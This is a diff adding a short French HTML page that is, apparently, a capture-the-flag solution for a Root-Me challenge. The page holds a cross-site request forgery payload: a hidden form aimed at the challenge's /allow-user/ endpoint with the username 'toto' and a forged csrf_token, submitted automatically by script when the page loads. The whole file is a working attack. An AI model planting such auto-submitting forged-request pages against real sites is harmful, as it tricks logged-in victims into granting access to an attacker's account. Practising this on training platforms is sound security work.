@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <title>Page de test</title>
+</head>
+<body>
+  <form id="csrf"
+        action="https://instance-01a21f21-6007-7220-8e26-9b8387014e64.challenges.root-me.pro/allow-user/"
+        method="GET">
+    <input type="hidden" name="username" value="toto">
+    <input type="hidden" name="csrf_token" value="dG90b290b3Q=">
+  </form>
+
+  <script>
+    document.getElementById("csrf").submit();
+  </script>
+</body>
+</html>
